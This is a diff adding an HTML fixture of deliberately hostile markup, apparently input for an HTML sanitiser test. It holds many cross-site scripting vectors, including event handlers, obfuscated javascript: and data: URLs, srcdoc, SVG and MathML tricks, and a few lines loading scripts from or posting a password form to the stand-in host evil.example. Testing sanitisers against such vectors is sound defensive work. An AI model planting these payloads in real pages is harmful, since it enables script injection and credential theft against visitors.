@@ -1,0 +1,38 @@
+<!-- Invented hostile HTML for the sanitiser test. Every line tries something that must come out inert. -->
+<h1 onclick="steal()">A headline that is an h1</h1>
+<p style="position:fixed;top:0" class="evil" id="main" data-x="1" title="tooltip" lang="xx" dir="rtl">Plain words with <b onmouseover="steal()">bold</b>.</p>
+<script>alert("script")</script>
+<SCRIPT SRC="https://evil.example/x.js"></SCRIPT>
+<img src="https://cdn.example/a.png" onerror="alert('img')" alt="A picture" style="width:9999px">
+<img src="javascript:alert('src')" alt="no">
+<img src="data:image/png;base64,iVBORw0KGgo=" alt="data">
+<a href="javascript:alert('link')">a javascript link</a>
+<img src="https://cdn.example/b.png" alt="x><script>alert(1)</script>">
+<a href="&#x20;javascript:alert('entity')">an entity-prefixed link</a>
+<a href="   javascript:alert('space')">a space-prefixed link</a>
+<a href="java&#x09;script:alert('tab')">a tab-split link</a>
+<a href="&#106;avascript:alert('decimal')">a decimal-entity link</a>
+<img src="https://cdn.example/c.png" srcset="javascript:alert('srcset') 1x" alt="srcset">
+<a href="//evil.example/path">a protocol-relative link</a>
+<div class="unembedded-note"><p>A note whose class merely contains the letters.</p></div>
+<a href="JaVaScRiPt:alert('link')">a mixed-case javascript link</a>
+<a href="vbscript:msgbox('x')">a vbscript link</a>
+<a href="data:text/html,<script>alert(1)</script>">a data link</a>
+<a href="https://ok.example/page" target="_blank" onclick="steal()">a good link</a>
+<a href="/relative/path">a relative link</a>
+<iframe src="https://www.youtube.com/embed/abcdefghijk" onload="alert('iframe')"></iframe>
+<iframe srcdoc="<script>alert('srcdoc')</script>"></iframe>
+<svg onload="alert('svg')"><script>alert('svg script')</script><a xlink:href="javascript:alert(1)">svg link</a></svg>
+<math><mtext><img src=x onerror="alert('math')"></mtext></math>
+<object data="https://evil.example/x.swf"></object>
+<embed src="https://evil.example/x.swf">
+<form action="https://evil.example/collect"><input name="password"><button>Send</button></form>
+<style>body{background:url("javascript:alert('css')")}</style>
+<link rel="stylesheet" href="https://evil.example/x.css">
+<meta http-equiv="refresh" content="0;url=https://evil.example/">
+<base href="https://evil.example/">
+<div class="twitter-tweet"><p>Embedded tweet text</p><a href="https://x.com/someone/status/123">link</a></div>
+<p>Footnote<a class="footnote-anchor" href="#footnote-1" id="footnote-anchor-1">1</a> and a <a href="#top">same-page link</a>.</p>
+<table border="1" onclick="steal()"><tr><td style="color:red">cell</td></tr></table>
+<details open ontoggle="alert('details')"><summary>more</summary>hidden</details>
+<p>Unclosed <em>tags <strong>here
